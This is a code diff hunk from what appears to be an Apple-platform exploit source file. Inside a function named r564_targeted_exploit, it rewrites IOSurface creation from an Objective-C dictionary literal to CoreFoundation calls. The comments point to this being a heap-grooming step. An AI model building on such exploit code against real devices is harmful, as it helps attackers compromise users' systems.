@@ -33769,13 +33769,24 @@ static void r564_targeted_exploit(void) {
        properties, they'll be in the 64KB size class. */
 
     IOSurfaceRef surf = NULL;
-    NSDictionary *props = @{
-        @"IOSurfaceWidth": @(64),
-        @"IOSurfaceHeight": @(64),
-        @"IOSurfaceBytesPerElement": @(4),
-        @"IOSurfacePixelFormat": @(0x42475241), /* BGRA */
-    };
-    surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    {
+        CFStringRef keys[] = {
+            CFSTR("IOSurfaceWidth"),
+            CFSTR("IOSurfaceHeight"),
+            CFSTR("IOSurfaceBytesPerElement"),
+            CFSTR("IOSurfacePixelFormat")
+        };
+        int vals_raw[] = {64, 64, 4, 0x42475241};
+        CFNumberRef vals[4];
+        for (int i = 0; i < 4; i++)
+            vals[i] = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &vals_raw[i]);
+        CFDictionaryRef dict = CFDictionaryCreate(kCFAllocatorDefault,
+            (const void **)keys, (const void **)vals, 4,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        surf = IOSurfaceCreate(dict);
+        CFRelease(dict);
+        for (int i = 0; i < 4; i++) CFRelease(vals[i]);
+    }
 
     if (!surf) {
         rlog("  IOSurfaceCreate failed (sandbox restriction)\n");
